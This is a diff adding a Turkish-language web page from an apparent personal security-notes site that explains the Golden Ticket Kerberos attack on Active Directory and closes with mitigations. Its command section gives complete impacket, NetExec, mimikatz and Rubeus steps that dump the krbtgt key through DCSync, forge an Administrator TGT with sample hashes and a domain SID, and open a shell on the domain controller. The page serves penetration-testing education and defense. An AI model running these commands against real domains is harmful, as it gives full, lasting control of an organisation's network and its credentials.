@@ -1,0 +1,470 @@
+<!doctype html>
+<html lang="tr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Golden Ticket · Yigit's Hacking Notes</title>
+<meta name="description" content="Golden Ticket: krbtgt key'iyle sahte TGT üretip domain'deki her servise istenen kullanıcı olarak erişme tekniği.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Hanken+Grotesk:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../../assets/css/site.css">
+<link rel="stylesheet" href="../../assets/css/anim.css">
+<link rel="icon" href="../../assets/favicon.svg" type="image/svg+xml">
+<script>try{var t=localStorage.getItem("theme");if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body>
+
+<header class="topbar">
+  <a class="brand" href="../../index.html">
+    <svg class="brand-mark" viewBox="0 0 32 32" aria-hidden="true"><defs><linearGradient id="bm-g" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#ff7a6e"/><stop offset="1" stop-color="#e2352b"/></linearGradient>
+              <!-- veritabanı sunucusu -->
+              <symbol id="i-db" viewBox="0 0 80 80">
+                <g transform="translate(4 4)" class="ic-sh">
+                  <path d="M20 18 V58 A20 7 0 0 0 60 58 V18 Z"/>
+                  <ellipse cx="40" cy="18" rx="20" ry="7"/>
+                </g>
+                <path class="ic-f" d="M20 18 V58 A20 7 0 0 0 60 58 V18"/>
+                <ellipse class="ic-f" cx="40" cy="18" rx="20" ry="7"/>
+                <path class="ic-s" d="M20 31 A20 7 0 0 0 60 31 M20 44 A20 7 0 0 0 60 44"/>
+                <circle class="ic-dot" cx="52" cy="40" r="1.7"/>
+              </symbol>
+
+              <!-- domain SID -->
+              <symbol id="i-sid" viewBox="0 0 64 64">
+                <rect class="ic-f" x="6" y="14" width="52" height="36" rx="4"/>
+                <circle class="ic-s" cx="21" cy="28" r="5"/>
+                <path class="ic-s" d="M12 43 a9 7 0 0 1 18 0 M36 26 H50 M36 33 H50 M36 40 H45"/>
+              </symbol>
+            </defs><rect width="32" height="32" rx="9" fill="url(#bm-g)"/><path d="M10 7.5h12.5A1.5 1.5 0 0 1 24 9v14a1.5 1.5 0 0 1-1.5 1.5H10A2 2 0 0 1 8 22.5v-13a2 2 0 0 1 2-2Z" fill="#fff"/><path d="M12 7.5v17" stroke="#e2352b" stroke-width="1.2" opacity=".35"/><path class="bm-cur" d="M14.5 13l3 3-3 3" fill="none" stroke="#e2352b" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"/><path d="M19 7.5v5l1.5-1.2 1.5 1.2v-5" fill="#e2352b"/></svg>
+    Yigit's Hacking Notes
+  </a>
+  <div class="top-actions">
+    <button class="icon-btn theme-btn" type="button" aria-label="Temayı değiştir">
+      <svg class="sun" viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"><circle cx="10" cy="10" r="3.6"/><path d="M10 1.5v2M10 16.5v2M1.5 10h2M16.5 10h2M4 4l1.4 1.4M14.6 14.6L16 16M4 16l1.4-1.4M14.6 5.4L16 4"/></svg>
+      <svg class="moon" viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linejoin="round"><path d="M16.5 12.2A7 7 0 0 1 7.8 3.5a7 7 0 1 0 8.7 8.7Z"/></svg>
+    </button>
+  </div>
+</header>
+
+<div class="layout">
+  <nav class="sidebar" aria-label="Konular">
+    <div class="nav-group">
+      <div class="nav-head">
+        <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.4" stroke-linejoin="round"><rect x="5.5" y="1.5" width="5" height="3.5" rx="1"/><rect x="1.5" y="11" width="5" height="3.5" rx="1"/><rect x="9.5" y="11" width="5" height="3.5" rx="1"/><path d="M8 5v3M4 11V8h8v3"/></svg>
+        Active Directory
+      </div>
+      <div class="nav-sub">Kerberos</div>
+      <ul class="nav-list">
+        <li><a href="../kerberoasting/index.html">Kerberoasting</a></li>
+        <li><a href="../asreproasting/index.html">AS-REP Roasting</a></li>
+        <li><a href="../silver-ticket/index.html">Silver Ticket</a></li>
+        <li><a href="index.html" aria-current="page">Golden Ticket</a></li>
+      </ul>
+      <div class="nav-sub">Delegation</div>
+      <ul class="nav-list">
+        <li><a href="../unconstrained-delegation/index.html">Unconstrained Delegation</a></li>
+        <li><a href="../constrained-delegation/index.html">Constrained Delegation</a></li>
+        <li><a href="../rbcd/index.html">RBCD</a></li>
+      </ul>
+    </div>
+  </nav>
+
+  <main class="content">
+    <div class="page">
+    <article class="article">
+      <p class="eyebrow">
+        <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linejoin="round"><rect x="5.5" y="1.5" width="5" height="3.5" rx="1"/><rect x="1.5" y="11" width="5" height="3.5" rx="1"/><rect x="9.5" y="11" width="5" height="3.5" rx="1"/><path d="M8 5v3M4 11V8h8v3"/></svg>
+        Active Directory <span class="sep">/</span> Kerberos
+      </p>
+      <h1>Golden Ticket</h1>
+
+      <h2 id="nedir">Golden Ticket nedir?<a class="hash" href="#nedir">#</a></h2>
+      <p>Golden Ticket, krbtgt hesabının key'iyle sahte bir <span data-k="tgt">TGT</span> üretilmesidir. KDC bütün TGT'leri <span data-k="krbtgt">krbtgt</span> key'iyle şifreler ve açabildiği her TGT'nin içindekine güvenir. Bu key'e sahip olan, istediği kullanıcı ve grup bilgisiyle kendi TGT'sini yazabilir.</p>
+      <p>Sahte TGT ile istenen her service ticket'a TGT'deki <span data-k="pac">PAC</span> kopyalanır. Böylece saldırgan domain'deki her servise Domain Admins üyesi olarak erişir. <a href="../silver-ticket/index.html">Silver Ticket</a> tek bir servise erişim verirken Golden Ticket bütün domain'e erişim verir.</p>
+      <p>krbtgt hash'i genelde domain ele geçirildikten sonra <span data-k="dcsync">DCSync</span> ile alınır. Bu yüzden Golden Ticket bir erişim yolundan çok kalıcılık yöntemidir: krbtgt parolası nadiren değiştiği için aynı key aylarca, hatta yıllarca kullanılabilir.</p>
+
+      <h2 id="gereklilikler">Gereklilikler<a class="hash" href="#gereklilikler">#</a></h2>
+      <div class="req-grid">
+        <div class="req">
+          <span class="req-ic"><svg viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><circle cx="6.5" cy="10" r="3.5"/><path d="M10 10h7.5M15 10v3M17.5 10v2"/></svg></span>
+          <div>
+            <h3>krbtgt key'i</h3>
+            <p>krbtgt hesabının NT hash'i ya da AES256 key'i. DCSync ile ya da DC üzerindeki NTDS.dit dosyasından alınır.</p>
+          </div>
+        </div>
+        <div class="req">
+          <span class="req-ic"><svg viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><rect x="2.5" y="4.5" width="15" height="11" rx="2"/><circle cx="7" cy="9" r="1.8"/><path d="M4.5 13a2.6 2 0 0 1 5 0M11.5 8.5h3.5M11.5 11.5h2.5"/></svg></span>
+          <div>
+            <h3>Domain SID</h3>
+            <p>PAC'e yazılan kullanıcı ve grup SID'leri için.</p>
+          </div>
+        </div>
+        <div class="req">
+          <span class="req-ic"><svg viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linejoin="round"><rect x="3" y="3" width="14" height="5" rx="1.5"/><rect x="3" y="12" width="14" height="5" rx="1.5"/><path d="M6 5.5h.1M6 14.5h.1" stroke-linecap="round"/></svg></span>
+          <div>
+            <h3>DC'ye erişim</h3>
+            <p>Kerberos (88). Sahte TGT ile service ticket istemek için.</p>
+          </div>
+        </div>
+      </div>
+
+      <h2 id="kosullar">Zafiyet hangi koşullarda oluşur?<a class="hash" href="#kosullar">#</a></h2>
+      <ol class="conds">
+        <li>
+          <h3>krbtgt key'i ele geçirilmiş</h3>
+          <p>Replikasyon yetkisi olan bir hesapla DCSync yapılarak ya da DC'de admin olarak NTDS.dit okunarak alınır. Yani domain zaten ele geçirilmiştir.</p>
+        </li>
+        <li>
+          <h3>krbtgt parolası değişmemiş</h3>
+          <p>Parola değişince eski key'le üretilen TGT'ler geçersiz olur. KDC bir önceki parolayı da kabul ettiği için parolanın iki kez değiştirilmesi gerekir.</p>
+        </li>
+        <li>
+          <h3>Ticket gerçek bir hesap adına</h3>
+          <p>2022'deki güncellemelerden sonra DC'ler TGT'deki kullanıcının domain'de gerçekten var olup olmadığına bakar. Bu yüzden ticket, Administrator (RID 500) gibi var olan bir hesap adına üretilir.</p>
+        </li>
+      </ol>
+
+      <h2 id="akis">Akış<a class="hash" href="#akis">#</a></h2>
+
+      <div class="anim" id="kr-anim" tabindex="0" aria-label="Golden Ticket animasyonu. Sol ve sağ ok tuşlarıyla adımlar arasında geçebilirsin.">
+        <div class="anim-head">
+          <span class="anim-title">
+            <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linejoin="round"><path d="M2.5 4.5h11a1 1 0 0 1 1 1v1.5a1.5 1.5 0 0 0 0 3V11.5a1 1 0 0 1-1 1h-11a1 1 0 0 1-1-1V10a1.5 1.5 0 0 0 0-3V5.5a1 1 0 0 1 1-1Z"/><path d="M6 5v7" stroke-dasharray="1.5 1.5"/></svg>
+            Golden Ticket akışı
+          </span>
+          <span class="legend">
+            <span class="lg k1"><i></i>krbtgt key</span>
+            <span class="lg k2"><i></i>service key</span>
+          </span>
+        </div>
+
+        <div class="anim-stage-wrap">
+          <svg class="stage" viewBox="0 0 960 560" role="img" aria-labelledby="kr-svg-title kr-svg-desc">
+            <title id="kr-svg-title">Golden Ticket akışı</title>
+            <desc id="kr-svg-desc">Saldırgan krbtgt hash'i ve domain SID ile kendi makinesinde Administrator adına sahte bir TGT üretir, bu TGT ile DC01'den cifs/dc01 için service ticket alır ve DC01'e Administrator olarak bağlanır.</desc>
+            <defs>
+
+              <marker id="arr" viewBox="0 0 10 10" refX="7" refY="5" markerWidth="8" markerHeight="8" orient="auto">
+                <path d="M2,1.5 L7.5,5 L2,8.5" class="arr"/>
+              </marker>
+
+              <!-- saldırgan dizüstü -->
+              <symbol id="i-laptop" viewBox="0 0 80 80">
+                <rect class="ic-sh" x="16" y="17" width="48" height="34" rx="4"/>
+                <path class="ic-sh" d="M8 61 H72 L67 53 H13 Z"/>
+                <rect class="ic-f" x="12" y="13" width="48" height="34" rx="4"/>
+                <path class="ic-f" d="M4 57 H68 L63 49 H9 Z"/>
+                <path class="ic-s" d="M21 24 l7 5.5 -7 5.5"/>
+                <path class="ic-s" d="M32 37 h11"/>
+                <path class="ic-s" d="M29 53 h14" style="stroke-width:1.6"/>
+              </symbol>
+
+              <!-- domain controller: kasa + anahtarlık rozeti -->
+              <symbol id="i-dc" viewBox="0 0 80 80">
+                <rect class="ic-sh" x="26" y="10" width="32" height="60" rx="4"/>
+                <rect class="ic-f" x="22" y="6" width="32" height="60" rx="4"/>
+                <path class="ic-s" d="M29 17 H47 M29 25 H47 M29 33 H47"/>
+                <circle class="ic-dot" cx="30" cy="56" r="1.9"/>
+                <circle class="ic-dot" cx="36" cy="56" r="1.9"/>
+                <circle class="ic-sh" cx="58" cy="57" r="13"/>
+                <circle class="ic-f ic-k" cx="55" cy="54" r="13"/>
+                <circle class="ic-s ic-k" cx="49.5" cy="54" r="3.6"/>
+                <path class="ic-s ic-k" d="M53.2 54 H62 M59.2 54 V58 M62 54 V57"/>
+              </symbol>
+
+              <!-- ticket -->
+              <symbol id="i-ticket" viewBox="0 0 88 50">
+                <path class="ic-sh" transform="translate(3 3)" d="M4 1 H78 A3 3 0 0 1 81 4 V16 A6 6 0 0 0 81 28 V40 A3 3 0 0 1 78 43 H4 A3 3 0 0 1 1 40 V28 A6 6 0 0 0 1 16 V4 A3 3 0 0 1 4 1 Z"/>
+                <path class="ic-f" d="M4 1 H78 A3 3 0 0 1 81 4 V16 A6 6 0 0 0 81 28 V40 A3 3 0 0 1 78 43 H4 A3 3 0 0 1 1 40 V28 A6 6 0 0 0 1 16 V4 A3 3 0 0 1 4 1 Z" style="stroke-width:1.8"/>
+                <path class="ic-s ic-perf" d="M22 6 V38"/>
+                <path class="ic-s" d="M8 16 h8 M8 22 h6 M8 28 h8" style="stroke-width:1.6"/>
+              </symbol>
+
+              <!-- kilit (kapalı / açık) -->
+              <symbol id="i-lock" viewBox="0 0 20 22">
+                <path class="ic-s" d="M5.5 10 V7 a4.5 4.5 0 0 1 9 0 V10"/>
+                <rect class="ic-body" x="2" y="9.5" width="16" height="11.5" rx="2.2"/>
+                <circle class="ic-hole" cx="10" cy="15" r="1.8"/>
+              </symbol>
+              <symbol id="i-lock-open" viewBox="0 0 20 22">
+                <path class="ic-s" d="M5.5 10 V5 a4.5 4.5 0 0 1 9 0 V6.2"/>
+                <rect class="ic-body" x="2" y="9.5" width="16" height="11.5" rx="2.2"/>
+                <circle class="ic-hole" cx="10" cy="15" r="1.8"/>
+              </symbol>
+
+              <!-- key -->
+              <symbol id="i-key" viewBox="0 0 30 16">
+                <circle class="ic-s" cx="7" cy="8" r="4.6"/>
+                <path class="ic-s" d="M11.6 8 H28 M23 8 V12.4 M27 8 V11"/>
+              </symbol>
+
+              <!-- GPU -->
+              <symbol id="i-gpu" viewBox="0 0 64 42">
+                <rect class="ic-sh" x="5" y="7" width="58" height="28" rx="3"/>
+                <rect class="ic-f" x="2" y="4" width="58" height="28" rx="3"/>
+                <circle class="ic-s" cx="19" cy="18" r="8.5"/>
+                <circle class="ic-s" cx="43" cy="18" r="8.5"/>
+                <path class="ic-s" d="M19 11 v14 M12 18 h14 M43 11 v14 M36 18 h14" style="stroke-width:1.4"/>
+                <path class="ic-s" d="M14 32 v5 h26 v-5"/>
+              </symbol>
+
+              <!-- zarf: AS-REP enc-part -->
+              <symbol id="i-env" viewBox="0 0 88 50">
+                <rect class="ic-f" x="1" y="1" width="80" height="42" rx="4" style="stroke-width:1.8"/>
+                <path class="ic-s" d="M4 4 L41 25 L78 4" style="stroke-width:1.6"/>
+              </symbol>
+
+              <!-- kullanıcı adı listesi -->
+              <symbol id="i-list" viewBox="0 0 64 64">
+                <rect class="ic-f" x="12" y="4" width="40" height="54" rx="4"/>
+                <path class="ic-s" d="M20 16 H44 M20 26 H40 M20 46 H36"/>
+                <rect class="ic-acc" x="17" y="31" width="30" height="9" rx="2"/>
+              </symbol>
+
+              <!-- file server -->
+              <symbol id="i-fs" viewBox="0 0 80 80">
+                <rect class="ic-f" x="22" y="6" width="32" height="60" rx="4"/>
+                <path class="ic-s" d="M29 17 H47 M29 25 H47 M29 33 H47"/>
+                <circle class="ic-dot" cx="30" cy="56" r="1.9"/>
+                <circle class="ic-dot" cx="36" cy="56" r="1.9"/>
+                <circle class="ic-f" cx="55" cy="54" r="13"/>
+                <path class="ic-s" d="M48 50.5 a1.5 1.5 0 0 1 1.5 -1.5 h3.5 l2 2 h5.5 a1.5 1.5 0 0 1 1.5 1.5 v6 a1.5 1.5 0 0 1 -1.5 1.5 h-11 a1.5 1.5 0 0 1 -1.5 -1.5 Z" style="stroke-width:1.6"/>
+              </symbol>
+            
+              <!-- delegation açık sunucu -->
+              <symbol id="i-srv" viewBox="0 0 80 80">
+                <rect class="ic-f" x="22" y="6" width="32" height="60" rx="4"/>
+                <path class="ic-s" d="M29 17 H47 M29 25 H47 M29 33 H47"/>
+                <circle class="ic-dot" cx="30" cy="56" r="1.9"/>
+                <circle class="ic-dot" cx="36" cy="56" r="1.9"/>
+                <circle class="ic-f" cx="55" cy="54" r="13"/>
+                <path class="ic-s" d="M48.5 58.5 c0 -5 3 -7.5 8 -7.5 h4.5 M58 47.5 l3.5 3.5 -3.5 3.5" style="stroke-width:1.8"/>
+              </symbol>
+</defs>
+
+            <rect class="stage-bg" width="960" height="560"/>
+
+            <g id="lanes">
+              <path id="lane-req" class="lane" d="M300,180 C420,128 560,128 666,180" marker-end="url(#arr)"/>
+              <path id="lane-res" class="lane" d="M666,214 C560,266 420,266 300,214" marker-end="url(#arr)"/>
+              <text id="lane-label" class="lane-label" x="483" y="124"></text>
+            </g>
+
+            <g id="arc-g">
+              <path id="arc" class="arc arc-ok" d="M268,138 C380,40 580,40 692,138"/>
+              <text id="arc-label" class="arc-label ok" x="480" y="40"></text>
+            </g>
+
+            <g id="n-att" transform="translate(250 196)">
+              <circle class="halo" cy="-4" r="46"/>
+              <use href="#i-laptop" x="-40" y="-44" width="80" height="80"/>
+              <text class="n-name" y="54">Saldırgan</text>
+              <text class="n-sub" y="71">krbtgt hash</text>
+            </g>
+            <g id="n-dc" transform="translate(710 196)">
+              <circle class="halo" cy="-4" r="46"/>
+              <use href="#i-dc" x="-40" y="-44" width="80" height="80"/>
+              <text class="n-name" y="54">DC01</text>
+              <text class="n-sub" y="71">KDC</text>
+            </g>
+
+            <g transform="translate(738 160)">
+              <g id="dc-ok" class="popper">
+                <circle r="11" class="ok-bg"/>
+                <path d="M-5,0 L-1.5,3.5 L5,-3.5" class="ok-mark"/>
+              </g>
+            </g>
+
+            <g id="tray">
+              <rect x="40" y="318" width="400" height="222" rx="10" class="panel"/>
+              <text x="58" y="343" class="panel-title">Elde olanlar</text>
+              <rect x="56" y="360" width="112" height="162" rx="8" class="slot"/>
+              <rect x="184" y="360" width="112" height="162" rx="8" class="slot"/>
+              <rect x="312" y="360" width="112" height="162" rx="8" class="slot"/>
+              <g id="loot-hash">
+                <rect x="56" y="360" width="112" height="162" rx="8" class="card"/>
+                <use href="#i-key" x="82" y="392" width="60" height="32" class="c-krb"/>
+                <text x="112" y="462" class="card-t">krbtgt</text>
+                <text x="112" y="482" class="card-s t-b">NT hash</text>
+                <text x="112" y="499" class="card-s">DCSync</text>
+              </g>
+              <g id="loot-tgt">
+                <rect x="184" y="360" width="112" height="162" rx="8" class="card"/>
+                <use href="#i-ticket" x="199" y="387" width="88" height="50"/>
+                <use href="#i-lock" x="242" y="399" width="18" height="20" class="c-krb"/>
+                <text x="240" y="462" class="card-t">Sahte TGT</text>
+                <text x="240" y="482" class="card-s t-a">Administrator</text>
+                <text x="240" y="499" class="card-s">krbtgt key'iyle</text>
+              </g>
+              <g id="loot-st">
+                <rect x="312" y="360" width="112" height="162" rx="8" class="card"/>
+                <use href="#i-ticket" x="327" y="387" width="88" height="50"/>
+                <use href="#i-lock" x="370" y="399" width="18" height="20" class="c-acc"/>
+                <text x="368" y="462" class="card-t">Service ticket</text>
+                <text x="368" y="482" class="card-s t-a">Administrator</text>
+                <text x="368" y="499" class="card-s">→ cifs/dc01</text>
+              </g>
+            </g>
+
+            <g id="zoom">
+              <rect x="472" y="318" width="448" height="222" rx="10" class="panel"/>
+              <text id="zoom-title" x="490" y="343" class="panel-title"></text>
+              <g id="zoom-body"></g>
+            </g>
+
+            <g id="fx"></g>
+          </svg>
+        </div>
+
+        <div class="anim-foot">
+          <div class="cap" id="kr-cap" aria-live="polite">
+            <div>
+              <div class="cap-n" id="cap-n">Adım 1 / 4</div>
+              <p class="cap-title" id="cap-title"></p>
+              <p class="cap-body" id="cap-body"></p>
+              <div class="cap-tech">
+                <code id="cap-tech"></code>
+                <button class="copy" type="button" id="cap-copy" aria-label="Kopyala" title="Kopyala">
+                  <svg class="i-copy" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.4" stroke-linejoin="round"><rect x="5" y="5" width="8.5" height="8.5" rx="1.6"/><path d="M11 5V3.6A1.6 1.6 0 0 0 9.4 2H3.6A1.6 1.6 0 0 0 2 3.6v5.8A1.6 1.6 0 0 0 3.6 11H5"/></svg>
+                  <svg class="i-ok" viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M3 8.5l3 3 7-7"/></svg>
+                </button>
+              </div>
+            </div>
+          </div>
+
+          <div class="ctls">
+            <button class="ctl" type="button" data-act="prev" aria-label="Önceki adım">
+              <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M10 3.5 5.5 8l4.5 4.5"/></svg>
+            </button>
+            <button class="ctl" type="button" data-act="replay" aria-label="Bu adımı tekrar oynat" title="Bu adımı tekrar oynat">
+              <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M3 8a5 5 0 1 0 1.6-3.7"/><path d="M3.6 1.8v2.9h2.9"/></svg>
+            </button>
+            <button class="ctl ctl-main" type="button" data-act="next" aria-label="Sonraki adım">
+              <span>Sonraki</span>
+              <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M6 3.5 10.5 8 6 12.5"/></svg>
+            </button>
+          </div>
+        </div>
+
+        <ol class="steps" id="kr-steps"></ol>
+      </div>
+
+      <h2 id="komutlar">Komutlar<a class="hash" href="#komutlar">#</a></h2>
+
+      <div class="tabs" data-tabs>
+        <div class="tab-list" role="tablist" aria-label="İşletim sistemi">
+          <button type="button" role="tab" id="tab-linux" aria-controls="panel-linux" aria-selected="true">
+            <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><rect x="1.5" y="2.5" width="13" height="11" rx="2"/><path d="m4.5 6.5 2 1.5-2 1.5M8.5 10h3"/></svg>
+            Linux
+          </button>
+          <button type="button" role="tab" id="tab-windows" aria-controls="panel-windows" aria-selected="false" tabindex="-1">
+            <svg viewBox="0 0 16 16" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linejoin="round"><rect x="1.5" y="2.5" width="13" height="11" rx="2"/><path d="M1.5 5.5h13"/></svg>
+            Windows
+          </button>
+        </div>
+
+        <div class="tab-panel" role="tabpanel" id="panel-linux" aria-labelledby="tab-linux">
+          <div class="cmd">
+            <h3><span class="n">1</span>krbtgt key'ini al</h3>
+            <div class="code" data-lang="bash"><pre><code>impacket-secretsdump -just-dc-user krbtgt -hashes :b4d9c2e17a3f8065d1e9a4c7f02b6e38 corp.local/Administrator@dc01.corp.local</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">2</span>Domain SID'i al</h3>
+            <div class="code" data-lang="bash"><pre><code>impacket-lookupsid -hashes :b4d9c2e17a3f8065d1e9a4c7f02b6e38 corp.local/Administrator@10.0.0.10 0
+
+<span class="cm"># NetExec</span>
+nxc ldap 10.0.0.10 -u Administrator -H b4d9c2e17a3f8065d1e9a4c7f02b6e38 --get-sid</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">3</span>TGT'yi üret</h3>
+            <div class="code" data-lang="bash"><pre><code>impacket-ticketer -nthash 7c1e9f04b2a85d3e6f19c0a7d4b3e821 -domain-sid S-1-5-21-1004336348-1177238915-682003330 -domain corp.local Administrator
+
+<span class="cm"># AES256 ile (RC4 ticket'lar daha kolay fark edilir)</span>
+impacket-ticketer -aesKey 9d4f1b7c2e8a60d35f1c9e4b7a2d08f6c3e1b95a7d4f20c8e6b1a93d5f7c2e04 -domain-sid S-1-5-21-1004336348-1177238915-682003330 -domain corp.local Administrator</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">4</span>Ticket'ı kullan</h3>
+            <div class="code" data-lang="bash"><pre><code>export KRB5CCNAME=Administrator.ccache
+impacket-psexec -k -no-pass dc01.corp.local
+
+<span class="cm"># NetExec</span>
+nxc smb dc01.corp.local --use-kcache</code></pre></div>
+          </div>
+        </div>
+
+        <div class="tab-panel" role="tabpanel" id="panel-windows" aria-labelledby="tab-windows" hidden>
+          <div class="cmd">
+            <h3><span class="n">1</span>krbtgt key'ini ve domain SID'i al</h3>
+            <div class="code" data-lang="cmd"><pre><code>mimikatz.exe "lsadump::dcsync /domain:corp.local /user:krbtgt" exit
+
+<span class="cm">:: domain SID</span>
+powershell -c "(Get-ADDomain).DomainSID.Value"</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">2</span>TGT'yi üret ve yükle</h3>
+            <div class="code" data-lang="cmd"><pre><code>Rubeus.exe golden /aes256:9d4f1b7c2e8a60d35f1c9e4b7a2d08f6c3e1b95a7d4f20c8e6b1a93d5f7c2e04 /user:Administrator /domain:corp.local /sid:S-1-5-21-1004336348-1177238915-682003330 /ptt
+
+<span class="cm">:: mimikatz</span>
+mimikatz.exe "kerberos::golden /domain:corp.local /sid:S-1-5-21-1004336348-1177238915-682003330 /aes256:9d4f1b7c2e8a60d35f1c9e4b7a2d08f6c3e1b95a7d4f20c8e6b1a93d5f7c2e04 /user:Administrator /ptt" exit</code></pre></div>
+          </div>
+
+          <div class="cmd">
+            <h3><span class="n">3</span>Ticket'ı kullan</h3>
+            <div class="code" data-lang="cmd"><pre><code>dir \\dc01.corp.local\C$
+PsExec.exe \\dc01.corp.local cmd</code></pre></div>
+          </div>
+        </div>
+      </div>
+
+      <h2 id="cozum">Çözüm<a class="hash" href="#cozum">#</a></h2>
+
+      <div class="fix">
+        <h3><span class="fix-n">1</span>krbtgt parolasını iki kez değiştir</h3>
+        <p>Domain ele geçirildiyse krbtgt parolası iki kez değiştirilmeli; ikinci değişiklikten önce replikasyonun bütün DC'lere ulaşması beklenmeli. Microsoft'un New-KrbtgtKeys.ps1 betiği bunu kontrollü şekilde yapar.</p>
+      </div>
+
+      <div class="fix">
+        <h3><span class="fix-n">2</span>Parolayı düzenli değiştir</h3>
+        <p>krbtgt parolası belirli aralıklarla, örneğin 180 günde bir değiştirilmeli. Böylece fark edilmeden alınmış eski key'ler kendiliğinden geçersiz olur.</p>
+      </div>
+
+      <div class="fix">
+        <h3><span class="fix-n">3</span>Replikasyon yetkisini kısıtla</h3>
+        <p>DS-Replication-Get-Changes-All yetkisi yalnızca DC'lerde ve gerçekten gereken hesaplarda olmalı. DCSync yapılamazsa krbtgt hash'i DC'ye girmeden alınamaz.</p>
+      </div>
+
+      <div class="fix">
+        <h3><span class="fix-n">4</span>Domain Admin hesaplarını DC'lerde tut</h3>
+        <p>Domain Admin hesapları yalnızca DC'lere giriş yapmalı. Başka makinelerde bırakılan credential'lar domain'in ele geçirilmesinin en yaygın yoludur.</p>
+      </div>
+
+      <footer class="footer">Yiğit Şengezer</footer>
+    </article>
+    <aside class="toc" aria-label="Bu sayfada">
+      <p class="toc-t">Bu sayfada</p>
+      <ul>
+        <li><a href="#nedir">Golden Ticket nedir?</a></li>
+        <li><a href="#gereklilikler">Gereklilikler</a></li>
+        <li><a href="#kosullar">Koşullar</a></li>
+        <li><a href="#akis">Akış</a></li>
+        <li><a href="#komutlar">Komutlar</a></li>
+        <li><a href="#cozum">Çözüm</a></li>
+      </ul>
+    </aside>
+    </div>
+  </main>
+</div>
+
+<script src="../../assets/js/theme.js"></script>
+<script src="../../assets/js/tooltip.js"></script>
+<script src="../../assets/js/glossary.js"></script>
+<script src="../../assets/js/page.js"></script>
+<script src="../../assets/js/anim-core.js"></script>
+<script src="../../assets/js/golden-ticket.js"></script>
+</body>
+</html>
